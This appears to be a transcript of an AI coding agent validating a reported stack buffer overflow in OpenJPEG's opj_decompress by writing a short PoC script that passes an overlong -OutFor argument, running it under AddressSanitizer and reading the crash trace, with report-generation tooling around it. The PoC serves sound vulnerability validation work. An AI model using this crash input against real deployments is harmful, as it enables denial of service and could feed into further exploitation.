+   Help: /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -h
+
+exec
+/bin/bash -lc "/home/kery-qi/yf/openjpeg/build/bin/opj_decompress --help 2>&1 | sed -n '1,80p'; /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -h 2>&1 | sed -n '1,80p'" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+Invalid option -help
+[WARNING] An invalid option has been ignored.
+[ERROR] Required parameters are missing
+Example: /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -i image.j2k -o image.pgm
+   Help: /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -h
+
+This is the opj_decompress utility from the OpenJPEG project.
+It decompresses JPEG 2000 codestreams to various image formats.
+It has been compiled against openjp2 library v2.5.4.
+
+Parameters:
+-----------
+
+  -ImgDir <directory> 
+	Image file Directory path 
+  -OutFor <PBM|PGM|PPM|PNM|PAM|PGX|PNG|BMP|TIF|TIFF|RAW|YUV|RAWL|TGA>
+    REQUIRED only if -ImgDir is used
+	Output format for decompressed images.
+  -i <compressed file>
+    REQUIRED only if an Input image directory is not specified
+    Currently accepts J2K-files, JP2-files and JPT-files. The file type
+    is identified based on its suffix.
+  -o <decompressed file>
+    REQUIRED
+    Currently accepts formats specified above (see OutFor option)
+    Binary data is written to the file (not ascii). If a PGX
+    filename is given, there will be as many output files as there are
+    components: an indice starting from 0 will then be appended to the
+    output filename, just before the "pgx" extension. If a PGM filename
+    is given and there are more than one component, only the first component
+    will be written to the file.
+  -r <reduce factor>
+    Set the number of highest resolution levels to be discarded. The
+    image resolution is effectively divided by 2 to the power of the
+    number of discarded levels. The reduce factor is limited by the
+    smallest total number of decomposition levels among tiles.
+  -l <number of quality layers to decode>
+    Set the maximum number of quality layers to decode. If there are
+    less quality layers than the specified number, all the quality layers
+    are decoded.
+  -x  
+    Create an index file *.Idx (-x index_name.Idx) 
+  -d <x0,y0,x1,y1>
+    OPTIONAL
+    Decoding area
+    By default all the image is decoded.
+  -t <tile_number>
+    OPTIONAL
+    Set the tile number of the decoded tile. Follow the JPEG2000 convention from left-up to bottom-up
+    By default all tiles are decoded.
+  -p <comp 0 precision>[C|S][,<comp 1 precision>[C|S][,...]]
+    OPTIONAL
+    Force the precision (bit depth) of components.
+    There shall be at least 1 value. There is no limit on the number of values (comma separated, last values ignored if too much values).
+    If there are less values than components, the last value is used for remaining components.
+    If 'C' is specified (default), values are clipped.
+    If 'S' is specified, values are scaled.
+    A 0 value can be specified (meaning original bit depth).
+  -c first_comp_index[,second_comp_index][,...]
+    OPTIONAL
+    To limit the number of components to decoded.
+    Component indices are numbered starting at 0.
+  -force-rgb
+    Force output image colorspace to RGB
+  -upsample
+    Downsampled components will be upsampled to image size
+  -split-pnm
+    Split output components to different files when writing to PNM
+  -threads <num_threads|ALL_CPUS>
+    Number of threads to use for decoding or ALL_CPUS for all available cores.
+  -allow-partial
+    Disable strict mode to allow decoding partial codestreams.
+  -quiet
+    Disable output from the library and other output.
+
+
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..020a0864b05163492170da73f28791ed5b4a4cac
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress --OutFor "$payload"
+
+codex
+`opj_getopt_long` in this tree uses single-hyphen long options, matching the help text (`-OutFor`), so `--OutFor` was rejected before it reached the vulnerable branch. I’m correcting the runner to use the actual executable syntax and re-running it.
+apply patch
+patch: completed
+/home/kery-qi/yf/openjpeg/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..7a372a58995c816af6d9649280d93c0b32578f75
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"
+
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..7a372a58995c816af6d9649280d93c0b32578f75
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"
+
+codex
+I’m re-running the corrected executable PoC twice so the report can distinguish a one-off crash from a reproducible sanitizer finding.
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --cwd /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --timeout 10 -- bash pocs/run_outfor_overflow.sh' in /home/kery-qi/yf/openjpeg
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --cwd /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --timeout 10 -- bash pocs/run_outfor_overflow.sh' in /home/kery-qi/yf/openjpeg
+ succeeded in 2294ms:
+{
+  "artifact_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/artifacts",
+  "classification": {
+    "findings": [
+      {
+        "detail": "stack-buffer-overflow",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      }
+    ],
+    "sanitizer_detected": true,
+    "sanitizers": [
+      "ASan"
+    ]
+  },
+  "command": [
+    "bash",
+    "pocs/run_outfor_overflow.sh"
+  ],
+  "cwd": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005",
+  "duration_seconds": 2.301871,
+  "env": {
+    "ASAN_OPTIONS": "abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1",
+    "LSAN_OPTIONS": "detect_leaks=0",
+    "MSAN_OPTIONS": "halt_on_error=1:symbolize=1",
+    "TSAN_OPTIONS": "halt_on_error=1",
+    "UBSAN_OPTIONS": "halt_on_error=1:print_stacktrace=1"
+  },
+  "exit_code": -6,
+  "finished_utc": "2026-06-03T17:35:29.852750+00:00",
+  "id": "case-005",
+  "input_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs",
+  "output_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005",
+  "poc_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/pocs",
+  "started_utc": "2026-06-03T17:35:27.550879+00:00",
+  "stderr": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173527Z.stderr.txt",
+  "stdout": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173527Z.stdout.txt",
+  "timed_out": false,
+  "timeout_seconds": 10.0
+}
+
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..7a372a58995c816af6d9649280d93c0b32578f75
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"
+
+ succeeded in 3312ms:
+{
+  "artifact_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/artifacts",
+  "classification": {
+    "findings": [
+      {
+        "detail": "stack-buffer-overflow",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      }
+    ],
+    "sanitizer_detected": true,
+    "sanitizers": [
+      "ASan"
+    ]
+  },
+  "command": [
+    "bash",
+    "pocs/run_outfor_overflow.sh"
+  ],
+  "cwd": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005",
+  "duration_seconds": 3.319437,
+  "env": {
+    "ASAN_OPTIONS": "abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1",
+    "LSAN_OPTIONS": "detect_leaks=0",
+    "MSAN_OPTIONS": "halt_on_error=1:symbolize=1",
+    "TSAN_OPTIONS": "halt_on_error=1",
+    "UBSAN_OPTIONS": "halt_on_error=1:print_stacktrace=1"
+  },
+  "exit_code": -6,
+  "finished_utc": "2026-06-03T17:35:30.869675+00:00",
+  "id": "case-005",
+  "input_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs",
+  "output_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005",
+  "poc_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/pocs",
+  "started_utc": "2026-06-03T17:35:27.550238+00:00",
+  "stderr": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173527Z.stderr.txt",
+  "stdout": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173527Z.stdout.txt",
+  "timed_out": false,
+  "timeout_seconds": 10.0
+}
+
+codex
+The corrected executable invocation triggers ASan as expected. The two parallel runs collided on the helper’s timestamped run filename, so I’m adding one more sequential confirming run to keep distinct evidence files.
+exec
+/bin/bash -lc 'sleep 1; python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py run --out /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --cwd /home/kery-qi/yf/openjpeg/row-validation-output/case-005 --timeout 10 -- bash pocs/run_outfor_overflow.sh' in /home/kery-qi/yf/openjpeg
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..7a372a58995c816af6d9649280d93c0b32578f75
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"
+
+ succeeded in 3334ms:
+{
+  "artifact_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/artifacts",
+  "classification": {
+    "findings": [
+      {
+        "detail": "stack-buffer-overflow",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      },
+      {
+        "detail": "ASan",
+        "sanitizer": "ASan"
+      }
+    ],
+    "sanitizer_detected": true,
+    "sanitizers": [
+      "ASan"
+    ]
+  },
+  "command": [
+    "bash",
+    "pocs/run_outfor_overflow.sh"
+  ],
+  "cwd": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005",
+  "duration_seconds": 2.341067,
+  "env": {
+    "ASAN_OPTIONS": "abort_on_error=1:symbolize=1:detect_leaks=0:allocator_may_return_null=1",
+    "LSAN_OPTIONS": "detect_leaks=0",
+    "MSAN_OPTIONS": "halt_on_error=1:symbolize=1",
+    "TSAN_OPTIONS": "halt_on_error=1",
+    "UBSAN_OPTIONS": "halt_on_error=1:print_stacktrace=1"
+  },
+  "exit_code": -6,
+  "finished_utc": "2026-06-03T17:35:48.560942+00:00",
+  "id": "case-005",
+  "input_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs",
+  "output_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005",
+  "poc_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/pocs",
+  "started_utc": "2026-06-03T17:35:46.219875+00:00",
+  "stderr": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173546Z.stderr.txt",
+  "stdout": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173546Z.stdout.txt",
+  "timed_out": false,
+  "timeout_seconds": 10.0
+}
+
+codex
+I’m collecting the exact stack frames, generated metadata, and report template next, then I’ll write the English and Chinese reports and run the final completion gate.
+exec
+/bin/bash -lc "sed -n '1,180p' /home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs/20260603T173546Z.stderr.txt" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+=================================================================
+==1261181==ERROR: AddressSanitizer: stack-buffer-overflow on address 0x7e5549d00202 at pc 0x5823eae9f600 bp 0x7fff0e997f00 sp 0x7fff0e9976a0
+WRITE of size 130 at 0x7e5549d00202 thread T0
+    #0 0x5823eae9f5ff in vsprintf (/home/kery-qi/yf/openjpeg/build/bin/opj_decompress+0x9b5ff) (BuildId: 7523bdf9edc9cb4f835ff6ec9fff45f314e1f67e)
+    #1 0x5823eaea06fe in sprintf (/home/kery-qi/yf/openjpeg/build/bin/opj_decompress+0x9c6fe) (BuildId: 7523bdf9edc9cb4f835ff6ec9fff45f314e1f67e)
+    #2 0x5823eaf54882 in parse_cmdline_decoder /home/kery-qi/yf/openjpeg/src/bin/jp2/opj_decompress.c:699:13
+    #3 0x5823eaf58375 in main /home/kery-qi/yf/openjpeg/src/bin/jp2/opj_decompress.c:1365:9
+    #4 0x7e554c02a1c9 in __libc_start_call_main csu/../sysdeps/nptl/libc_start_call_main.h:58:16
+    #5 0x7e554c02a28a in __libc_start_main csu/../csu/libc-start.c:360:3
+    #6 0x5823eae797c4 in _start (/home/kery-qi/yf/openjpeg/build/bin/opj_decompress+0x757c4) (BuildId: 7523bdf9edc9cb4f835ff6ec9fff45f314e1f67e)
+
+Address 0x7e5549d00202 is located in stack of thread T0 at offset 514 in frame
+    #0 0x5823eaf54387 in parse_cmdline_decoder /home/kery-qi/yf/openjpeg/src/bin/jp2/opj_decompress.c:597
+
+  This frame has 6 object(s):
+    [32, 36) 'prec.i' (line 285)
+    [48, 49) 'mode.i' (line 286)
+    [64, 65) 'comma.i' (line 287)
+    [80, 336) 'long_option' (line 600)
+    [400, 420) 'optlist' (line 611)
+    [464, 514) 'outformat' (line 697) <== Memory access at offset 514 overflows this variable
+HINT: this may be a false positive if your program uses some custom stack unwind mechanism, swapcontext or vfork
+      (longjmp and C++ exceptions *are* supported)
+SUMMARY: AddressSanitizer: stack-buffer-overflow (/home/kery-qi/yf/openjpeg/build/bin/opj_decompress+0x9b5ff) (BuildId: 7523bdf9edc9cb4f835ff6ec9fff45f314e1f67e) in vsprintf
+Shadow bytes around the buggy address:
+  0x7e5549cfff80: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x7e5549d00000: f1 f1 f1 f1 f8 f2 f8 f2 f8 f2 00 00 00 00 00 00
+  0x7e5549d00080: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x7e5549d00100: 00 00 00 00 00 00 00 00 00 00 f2 f2 f2 f2 f2 f2
+  0x7e5549d00180: f2 f2 00 00 04 f2 f2 f2 f2 f2 00 00 00 00 00 00
+=>0x7e5549d00200:[02]f3 f3 f3 f3 f3 f3 f3 00 00 00 00 00 00 00 00
+  0x7e5549d00280: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x7e5549d00300: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x7e5549d00380: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x7e5549d00400: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+  0x7e5549d00480: 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
+Shadow byte legend (one shadow byte represents 8 application bytes):
+  Addressable:           00
+  Partially addressable: 01 02 03 04 05 06 07 
+  Heap left redzone:       fa
+  Freed heap region:       fd
+  Stack left redzone:      f1
+  Stack mid redzone:       f2
+  Stack right redzone:     f3
+  Stack after return:      f5
+  Stack use after scope:   f8
+  Global redzone:          f9
+  Global init order:       f6
+  Poisoned by user:        f7
+  Container overflow:      fc
+  Array cookie:            ac
+  Intra object redzone:    bb
+  ASan internal:           fe
+  Left alloca redzone:     ca
+  Right alloca redzone:    cb
+==1261181==ABORTING
+
+exec
+/bin/bash -lc "find /home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs -maxdepth 1 -type f -printf '%f %s bytes\\n' | sort" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+20260603T173439Z.run.json 1296 bytes
+20260603T173439Z.stderr.txt 258 bytes
+20260603T173439Z.stdout.txt 0 bytes
+20260603T173527Z.run.json 1548 bytes
+20260603T173527Z.stderr.txt 3295 bytes
+20260603T173527Z.stdout.txt 0 bytes
+20260603T173546Z.run.json 1548 bytes
+20260603T173546Z.stderr.txt 3295 bytes
+20260603T173546Z.stdout.txt 0 bytes
+
+exec
+/bin/bash -lc "sed -n '1,260p' /home/kery-qi/yf/openjpeg/row-validation-output/case-005/reports/case.md && sed -n '1,220p' /home/kery-qi/yf/openjpeg/row-validation-output/case-005/manifest.json && sed -n '1,160p' /home/kery-qi/yf/openjpeg/row-validation-output/case-005/case.json" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+# case-005 - sanitizer validation report
+
+## Verdict
+
+- Status: pending
+- Sanitizer evidence: pending
+- Reason: pending
+
+## Target
+
+- Repository: /home/kery-qi/yf/openjpeg
+- Commit: 6c4a29b00211eb0430fa0e5e890f1ce5c80f409f
+- Worktree dirty at init: True
+- Binary: /home/kery-qi/yf/openjpeg/build/bin/opj_decompress
+- Binary SHA-256: 80c40c53e9f7d1eee58e402901ba44848a07e073b0facfe73535d52c6712bc7c
+- Sanitizer family: 
+
+## Validation Mode
+
+- Mode: pending
+- Mode reason: pending
+- Confirming target: pending
+- Auxiliary harness used: pending
+
+## Harness Details
+
+- Harness used: pending
+- Harness necessity: pending
+- Related library: pending
+- Related library API/entrypoint: pending
+- Harness design rationale: pending
+- Harness evidence role: pending
+
+## Workspace
+
+- Output directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005
+- Workspace directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/workspace
+- Build directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/build
+- PoC directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/pocs
+- Input directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs
+- Run directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs
+- Artifact directory: /home/kery-qi/yf/openjpeg/row-validation-output/case-005/artifacts
+- Shared read-only artifacts: pending
+
+## Case
+
+- ID: case-005
+- File: src/bin/jp2/opj_decompress.c
+- Function: parse_cmdline_decoder
+- Type: Buffer Overflow
+- Notes: 
+
+## PoC
+
+- Files: pending
+- Command: pending
+- Working directory: pending
+- Environment: ASAN_OPTIONS/UBSAN_OPTIONS/MSAN_OPTIONS/TSAN_OPTIONS/LSAN_OPTIONS captured in run JSON
+- Timeout: pending
+
+## Evidence
+
+- Run log: pending
+- Exit code: pending
+- Sanitizer kind: pending
+- Relevant excerpt: pending
+- Relevant stack/source frames: pending
+
+## Reasoning
+
+pending
+
+## Limitations
+
+pending
+
+## Remediation Hint
+
+pending
+{
+  "binary": "/home/kery-qi/yf/openjpeg/build/bin/opj_decompress",
+  "binary_sha256": "80c40c53e9f7d1eee58e402901ba44848a07e073b0facfe73535d52c6712bc7c",
+  "created_utc": "2026-06-03T17:34:01.641370+00:00",
+  "record_source": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/row.json",
+  "record_source_type": "record_file",
+  "repo": "/home/kery-qi/yf/openjpeg",
+  "repo_commit": "6c4a29b00211eb0430fa0e5e890f1ce5c80f409f",
+  "repo_dirty": true
+}
+{
+  "artifact_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/artifacts",
+  "build_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/build",
+  "id": "case-005",
+  "input_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/inputs",
+  "output_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005",
+  "poc_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/pocs",
+  "record": {
+    "file": "src/bin/jp2/opj_decompress.c",
+    "function": "parse_cmdline_decoder",
+    "id": "case-005",
+    "type": "Buffer Overflow"
+  },
+  "report_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/reports",
+  "run_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/runs",
+  "tmp_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/tmp",
+  "workspace_dir": "/home/kery-qi/yf/openjpeg/row-validation-output/case-005/workspace"
+}
+
+exec
+/bin/bash -lc 'python3 /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/validate_case.py summarize --out /home/kery-qi/yf/openjpeg/row-validation-output/case-005' in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+/home/kery-qi/yf/openjpeg/row-validation-output/case-005/summary.runs.md
+
+diff --git a/row-validation-output/case-005/inputs/outfor_128.txt b/row-validation-output/case-005/inputs/outfor_128.txt
+new file mode 100644
+index 0000000000000000000000000000000000000000..7f372ddbd68c108e1ed2f3ea09ad6fab88c0f365
+--- /dev/null
++++ b/row-validation-output/case-005/inputs/outfor_128.txt
+@@ -0,0 +1 @@
++AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+diff --git a/row-validation-output/case-005/pocs/run_outfor_overflow.sh b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+new file mode 100644
+index 0000000000000000000000000000000000000000..7a372a58995c816af6d9649280d93c0b32578f75
+--- /dev/null
++++ b/row-validation-output/case-005/pocs/run_outfor_overflow.sh
+@@ -0,0 +1,7 @@
++#!/usr/bin/env bash
++set -eu
++
++case_dir="$(cd "$(dirname "$0")/.." && pwd)"
++payload="$(tr -d '\n' < "$case_dir/inputs/outfor_128.txt")"
++
++exec /home/kery-qi/yf/openjpeg/build/bin/opj_decompress -OutFor "$payload"
+
+exec
+/bin/bash -lc "sed -n '1,240p' /home/kery-qi/.codex/skills/sanitizer-vuln-validator/scripts/generate_zh_report.py" in /home/kery-qi/yf/openjpeg
+ succeeded in 0ms:
+#!/usr/bin/env python3
+"""Generate a Chinese report for one sanitizer validation case."""
+
+from __future__ import annotations
+
+import argparse
+import datetime as dt
+import json
+import re
+import sys
+from pathlib import Path
+from typing import Any
+
+import check_completion
+
+
+STATUS_LABELS = {
+    "confirmed": "成功验证",
+    "unconfirmed": "未成功验证",
+    "ambiguous": "证据不明确",
+    "skipped": "已跳过",
+    "blocked": "阻塞",
+    None: "未完成",
+}
+
+
+def die(message: str) -> None:
+    print(f"error: {message}", file=sys.stderr)
+    raise SystemExit(2)
+
+
+def read_json(path: Path) -> Any:
+    try:
+        return json.loads(path.read_text(encoding="utf-8"))
+    except json.JSONDecodeError as exc:
+        die(f"{path}: invalid JSON: {exc}")
+
+
+def md_cell(value: Any) -> str:
+    text = "" if value is None else str(value)
+    text = text.replace("\n", " ").replace("\r", " ").replace("|", "\\|")
+    return text.strip() or "-"
+
+
+def relative_link(base: Path, target: Path) -> str:
+    try:
+        return target.resolve().relative_to(base.resolve()).as_posix()
+    except ValueError:
+        return str(target)
+
+
+def first_matching_line(text: str, labels: list[str]) -> str:
+    label_pattern = "|".join(re.escape(label) for label in labels)
+    pattern = re.compile(rf"^\s*(?:[-*]\s*)?(?:{label_pattern})\s*[:：]\s*(.+?)\s*$", re.I | re.M)
+    match = pattern.search(text)
+    return match.group(1).strip() if match else ""
+
+
+def field_value(text: str, label: str) -> str:
+    return first_matching_line(text, [label]).strip()
+
+
+def present_or_unknown(value: str) -> str:
+    value = value.strip()
+    if not value or value.lower().strip("`*_:.") in {"pending", "none", "n/a", "na"}:
+        return "未填写"
+    return value
+
+
+def yes_like(value: str) -> bool:
+    return value.strip().strip("`*_:.").lower() in {"yes", "true", "y", "1", "used", "使用", "是", "有"}
+
+
+def section_excerpt(text: str, heading: str, max_chars: int = 220) -> str:
+    pattern = re.compile(rf"^##\s+{re.escape(heading)}\s*$", re.I | re.M)
+    match = pattern.search(text)
+    if not match:
+        return ""
+    rest = text[match.end() :]
+    next_heading = re.search(r"^##\s+", rest, re.M)
+    section = rest[: next_heading.start()] if next_heading else rest
+    lines = [line.strip("-* \t") for line in section.splitlines() if line.strip()]
+    return "；".join(lines)[:max_chars]
+
+
+def report_reason(report_text: str) -> str:
+    return (
+        first_matching_line(report_text, ["Reason", "原因"])
+        or section_excerpt(report_text, "Reasoning")
+        or section_excerpt(report_text, "Limitations")
+        or "未填写原因"
+    )
+
+
+def load_runs(out: Path) -> list[dict[str, Any]]:
+    runs: list[dict[str, Any]] = []
+    for path in sorted((out / "runs").glob("*.run.json")):
+        try:
+            data = json.loads(path.read_text(encoding="utf-8"))
+        except Exception:
+            continue
+        if isinstance(data, dict):
+            data["_path"] = str(path)
+            runs.append(data)
+    return runs
+
+
+def sanitizer_evidence(runs: list[dict[str, Any]]) -> str:
+    found: list[str] = []
+    for run in runs:
+        classification = run.get("classification", {})
+        if not isinstance(classification, dict):
+            continue
+        for item in classification.get("findings", []):
+            if not isinstance(item, dict):
+                continue
+            sanitizer = item.get("sanitizer", "")
+            detail = item.get("detail", "")
+            if not detail or detail == sanitizer:
+                continue
+            text = f"{sanitizer}: {detail}".strip(": ")
+            if text and text not in found:
+                found.append(text)
+        if not found:
+            for sanitizer in classification.get("sanitizers", []):
+                if sanitizer and sanitizer not in found:
+                    found.append(str(sanitizer))
+    return "；".join(found[:4]) or "无"
+
+
+def generate_report(out: Path, output: Path, allow_incomplete: bool) -> str:
+    manifest_path = out / "manifest.json"
+    case_path = out / "case.json"
+    report_path = out / "reports" / "case.md"
+    if not manifest_path.is_file():
+        die(f"missing manifest: {manifest_path}")
+    if not case_path.is_file():
